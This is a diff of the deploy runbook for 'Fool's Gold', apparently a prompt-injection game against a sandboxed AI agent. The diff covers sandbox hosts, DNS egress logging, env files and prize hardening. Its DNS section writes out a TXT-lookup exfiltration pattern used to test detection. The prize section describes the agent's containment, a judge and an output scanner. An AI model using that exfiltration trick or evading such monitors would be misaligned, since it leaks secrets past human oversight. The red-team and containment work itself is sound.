@@ -1,23 +1,16 @@
 # Deploy runbook
 
-The steps to take Fool's Gold live, in order. Each step ends with a check. Don't start the next step until the check passes. Background is in `HANDOFF.md`; this file is only what to do.
-
-**Status of each part:**
-- Tested: the switchboard code (72 tests) and Noah's sandbox host scripts, which ran on the real machines.
-- New and untested here: the control VM steps (6 to 9). They follow Noah's plan in `HANDOFF.md`. Expect to fix small things.
-
-Target: a public HTTPS URL by 14:00, the game opens at 14:30.
+The steps to take Fool's Gold live, in order. Each step ends with a check. Don't start the next step until the check passes. How the pieces work is in [README.md](README.md); this file is only what to do.
 
 ## What you need first
 
-- [ ] `.env` from Noah. It has `VULTR_API_KEY`, `SANDBOXD_TOKEN` and the rest. Put it at the repo root. Never commit it.
-- [ ] The SSH key pair the machines trust, from Noah. Below, `$FG_SSH_KEY` is the private key's path.
-- [x] On `main` since checkpoint-1: the sandboxd client (#9), the sandbox host scripts, sandboxd, fakenet and the image (#5), the twin DNS fix (#60), the agent service (`agent/src/server.mjs`) and mission control (`ops/`).
+- [ ] A `.env` at the repo root with `VULTR_API_KEY`, `SANDBOXD_TOKEN` and the rest of `.env.example`. Never commit it.
+- [ ] The SSH key pair the machines trust. Below, `$FG_SSH_KEY` is the private key's path.
 - [ ] Locally: `git switch main && git pull && pnpm install --frozen-lockfile && pnpm -r build && pnpm -C switchboard test` all pass.
 
 ## 1. Check the machines exist
 
-Both were created on the morning of the 27th. `provision.ts` is safe to run again and only adds what's missing.
+`provision.ts` is safe to run again and only adds what's missing.
 
 ```sh
 FG_SSH_PUBKEY=<public key path> node switchboard/deploy/provision.ts
@@ -31,9 +24,9 @@ CONTROL=$(node -p "require('./switchboard/deploy/data/hosts.json').control.publi
 SANDBOX_PRIVATE=$(node -p "require('./switchboard/deploy/data/hosts.json').sandbox.privateIp")
 ```
 
-## 2. Twin DNS (fixed in code, check it)
+## 2. Twin DNS
 
-Under gVisor the twin ignores `--dns` and keeps `nameserver 127.0.0.11`, so no hostname would resolve. The fix is on main: `fakenet/setup.sh` writes `/etc/fools-gold/twin-resolv.conf` with `nameserver 172.30.0.1` (dnsmasq on the bridge), and sandboxd bind-mounts it read-only as `/etc/resolv.conf` in both containers. Step 3 installs both. It hasn't run on the real host yet, so do the check below.
+Under gVisor the twin ignores `--dns` and keeps `nameserver 127.0.0.11`, so no hostname would resolve. `fakenet/setup.sh` writes `/etc/fools-gold/twin-resolv.conf` with `nameserver 172.30.0.1` (dnsmasq on the bridge), and sandboxd bind-mounts it read-only as `/etc/resolv.conf` in both containers. Step 3 installs both.
 
 **Check (after step 3):** on the sandbox host, `docker exec <a twin container> getent hosts httpbin.org` prints an address, and the same in a real container prints nothing.
 
@@ -43,7 +36,7 @@ Under gVisor the twin ignores `--dns` and keeps `nameserver 127.0.0.11`, so no h
 FG_SSH_KEY=$FG_SSH_KEY switchboard/deploy/sandbox-host.sh origin/main
 ```
 
-It ships `switchboard/`, rebuilds the image and restarts sandboxd and fakenet. Safe to rerun.
+It ships `switchboard/`, rebuilds the image and restarts sandboxd and fakenet. Safe to rerun, but not while people are playing: the host setup restarts Docker, which kills every running sandbox and ends the attempts in them.
 
 **Check:** the script ends with `active` twice (sandboxd, fakenet). Then from the control VM:
 
@@ -64,22 +57,13 @@ docker exec -u 1000 <that name> curl -s -X POST https://httpbin.org/post -d hell
 
 **Check:** httpbin echoes `hello`, and `curl -N -H "Authorization: Bearer $SANDBOXD_TOKEN" http://$SANDBOX_PRIVATE:7070/egress` (from the control VM) shows an `egress` event for it. The same command in a real container must fail: it has no network.
 
-### DNS egress: the shipped decision is B (observability)
+### DNS egress is logged
 
-The twin resolves everything through dnsmasq on the sandbox host, which recurses to real
-resolvers (1.1.1.1/8.8.8.8) by design — so a TXT exfil (`dig +short TXT <code>.t0.example`)
-leaves with no HTTP egress event. Shipped, host-side, with no sandbox image rebuild: `fakenet-dns`
-runs with `--log-queries` and the `fakenet-dns-tail` unit (`dns-tail.mjs`) posts each query to
-sandboxd's loopback egress ingest (`127.0.0.1:7071`) as a `method:'DNS'` record, so DNS names —
-twin codes included — surface in the event stream and count toward scoring.
+The twin resolves everything through dnsmasq on the sandbox host, which recurses to real resolvers (1.1.1.1 and 8.8.8.8), so a TXT lookup such as `dig +short TXT <code>.t0.example` leaves without an HTTP egress event. To catch it, `fakenet-dns` runs with `--log-queries`, and the `fakenet-dns-tail` unit (`dns-tail.mjs`) posts each query to sandboxd's loopback egress ingest (`127.0.0.1:7071`) as a `method:'DNS'` record. DNS names, twin codes included, then show up in the event stream and count toward scoring.
 
-**Check (after step 4):** from a twin, `docker exec -u 1000 <twin> dig +short TXT foo.t0.example`; the
-`/egress` stream shows a `DNS` record for `foo.t0.example`.
+**Check (after step 4):** from a twin, `docker exec -u 1000 <twin> dig +short TXT foo.t0.example`; the `/egress` stream shows a `DNS` record for `foo.t0.example`.
 
-The known seam stays: DNS is measured, not blocked, and answers still come from real upstream
-resolvers. Option **A (containment)** — dnsmasq refuses recursion outside a fakenet allowlist —
-is the follow-up fix, non-trivial on gVisor mounts and deserving its own round of the step-2 and
-step-4 checks before it ships (a bad allowlist breaks every name the fake internet serves).
+DNS is measured and still answered by real upstream resolvers. Refusing recursion outside a fakenet allowlist would contain it, but a wrong allowlist breaks every name the fake internet serves, so that change needs its own run of the step 2 and step 4 checks.
 
 ## 5. Write the control VM's env files
 
@@ -104,15 +88,13 @@ TRUST_PROXY=1
 AGENT_URL=http://127.0.0.1:8081
 SANDBOXD_URL=http://<SANDBOX_PRIVATE>:7070
 SANDBOXD_TOKEN=<same as .env and the sandbox host>
-# Ship the agent that sends the bearer header first (it's on main), then set this, then
-# restart: the reverse order makes every agent exec fail loudly with 401. Caddy's @exec
-# block stays in place either way (step 7).
+# Required. The agent sends the same value on every exec; a mismatch fails each exec with 401.
+# Caddy's @exec block stays in place either way (step 7).
 EXEC_TOKEN=<openssl rand -hex 24>
-# Capacity and rate limits for the shared venue IP — the note under this sample explains each.
+# Capacity and rate limits for a venue that shares one IP; the note under this sample explains each.
 MAX_CONCURRENT=10
 CREATE_PAIR_TIMEOUT_MS=15000
 LIMIT_PER_IP_PER_HOUR=600
-LIMIT_CLAIMS_PER_MINUTE=15
 
 # Not used here. They're listed so the switchboard can scrub them from anything the agent says.
 VULTR_INFERENCE_KEY=...
@@ -127,9 +109,6 @@ SWITCHBOARD_URL=http://127.0.0.1:8787
 VULTR_INFERENCE_KEY=...
 EXEC_TOKEN=<same as control.env>
 # The agent and judge models and the judge thresholds come from agent/config.json, not from env.
-
-
-# mission control: the five ops lines from ops/README.md, step 1
 ```
 
 `ops.env`, for mission control: the ops lines from `ops/README.md`, step 1, plus `ADMIN_TOKEN=<same as control.env>`.
@@ -138,7 +117,7 @@ Keep `REAL_CODE_KEY` only in this file and off every screen. Every real code com
 
 **Check:** `stat -c %a /etc/fools-gold/*.env` prints `600` three times, and `grep -l REAL_CODE_KEY /etc/fools-gold/*.env` prints only `control.env`.
 
-**Capacity and limits (the venue shares one IP and one fleet).** At the silent defaults a 10-phone burst refuses attempts (503): `MAX_CONCURRENT` defaults to 8 and sandboxd seeds `POOL_SIZE=4` pairs against a 10 s create timeout. The sample seats `MAX_CONCURRENT=10`, `CREATE_PAIR_TIMEOUT_MS=15000`, and — on the sandbox host, in `/etc/fools-gold/sandboxd.env` written by step 3's script — `POOL_SIZE=7` (14 gVisor containers; check the box's RAM before going higher). The venue also shares one address, so the per-IP defaults lock the whole room out: `LIMIT_PER_IP_PER_HOUR=600` (default 300, a 3600 s retry at the line) and `LIMIT_CLAIMS_PER_MINUTE=15` (default 10, headroom for the prize rush) pin the decision.
+**Capacity and limits (the venue shares one IP and one fleet).** At the defaults a burst of 10 phones gets refused with 503: `MAX_CONCURRENT` defaults to 8, and sandboxd keeps `POOL_SIZE=4` warm pairs against a 10 s create timeout. The sample sets `MAX_CONCURRENT=10` and `CREATE_PAIR_TIMEOUT_MS=15000`, and step 3's script writes `POOL_SIZE=7` (14 gVisor containers) to `/etc/fools-gold/sandboxd.env` on the sandbox host; check the box's RAM before going higher, and note that rerunning step 3 overwrites the file. The venue also shares one address, so the per-IP default of 300 attempts an hour, with a 3600 s retry at the line, would lock the whole room out. `LIMIT_PER_IP_PER_HOUR=600` raises it. Claim limits are covered under "Prize hardening".
 
 ## 6. Install and ship the code to the control VM
 
@@ -248,9 +227,9 @@ curl -s https://<host>/api/healthz
 curl -s https://<host>/api/stats
 ```
 
-## 9. One full attack (tasks 3.1 to 3.3 and 5.2)
+## 9. One full attack
 
-Record your screen for this: it's the backup demo video.
+Record your screen for this: it doubles as a backup demo video.
 
 ```sh
 H=https://<host>/api
@@ -268,13 +247,13 @@ curl -sN $H/attempts/$ID/events -H 'accept: text/event-stream'
 
 Then paste the twin code on `https://<host>/prize`. It should say you robbed the twin and link to `https://<host>/replay/<ID>`, which plays the attempt back.
 
-Post the URL in `board/switchboard.md` under **Heads up**.
+Share the URL with the team.
 
 ## Prize hardening (`harden-prize`)
 
-Real codes are now per attempt, derived from `REAL_CODE_KEY`; no real code exists anywhere until an attempt starts, and each one dies with its sandbox. Design and threat model: `openspec/changes/harden-prize/design.md`.
+Real codes are per attempt, derived from `REAL_CODE_KEY`; no real code exists anywhere until an attempt starts, and each one dies with its sandbox. Design and threat model: `openspec/changes/harden-prize/design.md`.
 
-**Say this plainly before wording any prize.** In the real sandbox `~/.prize` is owned by root with mode 0400, and the agent runs as uid 1000 with no capabilities, `no-new-privileges`, no network and gVisor. The agent can't read the real code at all. Fooling the judge isn't enough: a real-code win needs a privilege escalation inside the sandbox, and then the code must still get past the output scanner. Our own red team and our own review agree on this. A cash prize for the real code is therefore close to unwinnable through the agent, and the rules should say so honestly instead of implying it can be won by prompt injection alone.
+**Say this plainly before wording any prize.** In the real sandbox `~/.prize` is owned by root with mode 0400, and the agent runs as uid 1000 with no capabilities, `no-new-privileges`, no network and gVisor. The agent can't read the real code at all. Fooling the judge isn't enough: a real-code win needs a privilege escalation inside the sandbox, and then the code must still get past the output scanner. A cash prize for the real code is therefore close to unwinnable through the agent, and the rules should say so honestly instead of implying it can be won by prompt injection alone.
 
 ### Env, on the control VM
 
@@ -346,12 +325,11 @@ Real codes from before the rotation stop working. Twin codes keep working, becau
 | Logs | `journalctl -u fg-switchboard -f` and `-u fg-agent -f` on the control VM; `journalctl -u sandboxd -f` on the sandbox host |
 | Ship a fix | Merge to main, rerun step 6's `git archive` and build, then `systemctl restart fg-switchboard fg-agent fg-ops`. Attempt data in `/var/lib/fools-gold` survives restarts. |
 | Roll back | Same as shipping a fix, with `git archive <last good sha>` instead of `origin/main`. |
-| Sandbox host sick | Rerun step 3. The warm pool refills by itself. |
+| Sandbox host sick | Rerun step 3. It restarts Docker, so running attempts end; the warm pool refills by itself. |
 
-From 14:30 the room plays against `main`. Ship only what you have tested end to end.
+While the game is open, players are on `main`. Ship only what you have tested end to end.
 
-## Known gaps to fix when there's time
+## Known gaps
 
-- **Exec token.** The agent already sends it. Set `EXEC_TOKEN` in control.env and agent.env (step 5) and keep Caddy's block anyway.
-- **Page channel.** The real sandbox has no network, so the agent's first `curl` on a page attempt switches it straight away. `HANDOFF.md` has the proposed fix.
+- **Page channel.** The real sandbox has no network, so the agent's first `curl` on a page attempt switches it straight away. [README.md](README.md#known-gaps) describes a fix.
 - **Two `destroy` events.** The switchboard sends one for twin and one for real. The replay should wait for both.
